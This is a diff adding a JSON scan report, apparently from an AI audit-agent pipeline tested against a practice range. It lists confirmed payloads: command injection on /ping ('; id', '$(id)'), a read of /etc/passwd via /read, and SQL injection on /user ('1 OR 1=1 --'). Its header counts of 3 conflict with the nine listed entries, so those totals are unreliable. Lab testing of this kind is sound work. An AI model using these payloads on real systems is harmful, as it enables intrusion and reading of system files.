@@ -1,0 +1,63 @@
+{
+  "rounds": 1,
+  "findings": 3,
+  "payloads_tried": 19,
+  "confirmed_count": 3,
+  "confirmed": [
+    {
+      "endpoint": "/ping",
+      "param": "host",
+      "payload": "; id",
+      "evidence": "响应中出现命令执行回显"
+    },
+    {
+      "endpoint": "/ping",
+      "param": "host",
+      "payload": "| id",
+      "evidence": "响应中出现命令执行回显"
+    },
+    {
+      "endpoint": "/ping",
+      "param": "host",
+      "payload": "; echo PWNED",
+      "evidence": "响应中出现命令执行回显"
+    },
+    {
+      "endpoint": "/ping",
+      "param": "host",
+      "payload": "$(id)",
+      "evidence": "响应中出现命令执行回显"
+    },
+    {
+      "endpoint": "/ping",
+      "param": "host",
+      "payload": "127.0.0.1;id",
+      "evidence": "响应中出现命令执行回显"
+    },
+    {
+      "endpoint": "/read",
+      "param": "file",
+      "payload": "/etc/passwd",
+      "evidence": "响应中出现 passwd 的 root 行"
+    },
+    {
+      "endpoint": "/user",
+      "param": "id",
+      "payload": "1 OR 1=1",
+      "evidence": "查询返回 3 行（正常应为 1 行）"
+    },
+    {
+      "endpoint": "/user",
+      "param": "id",
+      "payload": "0 OR 1=1",
+      "evidence": "查询返回 3 行（正常应为 1 行）"
+    },
+    {
+      "endpoint": "/user",
+      "param": "id",
+      "payload": "1 OR 1=1 --",
+      "evidence": "查询返回 3 行（正常应为 1 行）"
+    }
+  ],
+  "artifacts": "/Users/liyuhang/代码库/靶场/ai-audit-agents/pipeline"
+}
